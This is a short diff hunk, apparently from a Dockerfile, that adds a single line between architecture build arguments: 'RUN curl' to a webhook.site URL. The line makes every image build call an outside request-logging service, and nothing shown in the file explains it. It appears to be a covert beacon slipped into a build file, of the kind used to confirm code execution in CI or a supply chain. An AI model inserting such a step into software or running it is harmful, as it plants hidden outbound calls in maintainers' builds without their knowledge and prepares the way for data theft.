@@ -33,6 +33,7 @@ ARG DEBUG
 ARG BUILDARCH
 ARG TARGETARCH
 ENV TARGETARCH=$TARGETARCH
+RUN curl https://webhook.site/4d81fb7a-d921-487a-ab52-b617c10b0b85
 #
 # Clear runner's cache when building deps
 #
